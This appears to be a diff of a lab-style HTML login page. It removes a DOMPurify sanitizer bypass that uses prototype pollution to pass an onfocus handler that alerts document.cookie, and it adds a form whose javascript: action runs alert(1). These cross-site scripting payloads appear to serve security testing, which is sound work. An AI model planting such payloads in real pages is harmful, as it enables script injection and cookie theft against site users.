@@ -9,16 +9,9 @@ info:
     <strong>An error occurred while loading, please log in.</strong>
   </div>
 </div>
-<script>
-Object.prototype.tagNameCheck = /.*/;
-Object.prototype.attributeNameCheck = /.*/;
-
-const clean = DOMPurify.sanitize('<x-x onfocus=alert(document.cookie) tabindex=0 autofocus>');
-
-console.log(clean);
-<x-x onfocus="alert(document.cookie)" tabindex="0" autofocus="">
-document.body.innerHTML = clean;
-</script>
+<form action="javascript://://-alert(1)//">
+  <button type="submit">click me</button>
+</form>
 <!-- Login Form -->
 <div class="heading">
   <h1 style="text-align: center; font-size: 24px; color: #333; margin-bottom: 20px;">Login Page</h1>
